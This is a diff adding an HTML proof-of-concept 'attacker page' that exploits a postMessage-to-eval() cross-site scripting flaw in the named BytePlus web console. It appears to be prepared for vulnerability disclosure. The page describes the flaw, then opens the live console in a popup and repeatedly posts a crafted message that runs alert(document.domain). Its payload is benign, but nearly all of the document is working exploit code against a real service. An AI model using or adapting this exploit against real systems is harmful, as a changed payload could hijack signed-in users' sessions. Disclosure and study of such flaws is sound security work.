@@ -1,0 +1,29 @@
+<!doctype html>
+<html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>Attacker page: console.byteplus.com postMessage XSS</title></head>
+<body style="font-family:sans-serif;padding:2em">
+<h1>Attacker page (another origin)</h1>
+<p>Demonstrates: a script bundled in console.byteplus.com listens for <code>message</code> events with <code>data.from === "iaas-dev-platform"</code>, does not check the sender's origin, and passes <code>switchConfig.observerTarget</code> to <code>eval()</code>. One click here runs <code>alert(document.domain)</code> in the signed-in console. This page collects nothing.</p>
+<button id="go" style="font-size:1.2em;padding:.6em 1.2em">Open</button>
+<pre id="log"></pre>
+<script>
+var q = new URLSearchParams(location.search);
+var delay = Math.min(parseInt(q.get('delay') || '0', 10) || 0, 60000); // only for screenshots
+var TARGET = 'https://console.byteplus.com/db/region:db+ap-southeast-1/rds-pg/list?projectName=default';
+var MSG = { from: 'iaas-dev-platform', switchConfig: {
+  observerTarget: 'window.__bz||(window.__bz=1,alert(document.domain)),document.documentElement',
+  configs: [{ switch: true, js: [{ content: '0' }] }]
+} };
+document.getElementById('go').onclick = function () {
+  var w = window.open(TARGET, 'bz_console_v2'), n = 0;
+  document.getElementById('log').textContent = w ? 'target opened, sending message' : 'popup blocked';
+  if (!w) return;
+  setTimeout(function () {
+    var t = setInterval(function () {
+      if (w.closed || ++n > 30) return clearInterval(t);
+      w.postMessage(MSG, 'https://console.byteplus.com');
+    }, 1000);
+  }, delay);
+};
+</script>
+</body></html>
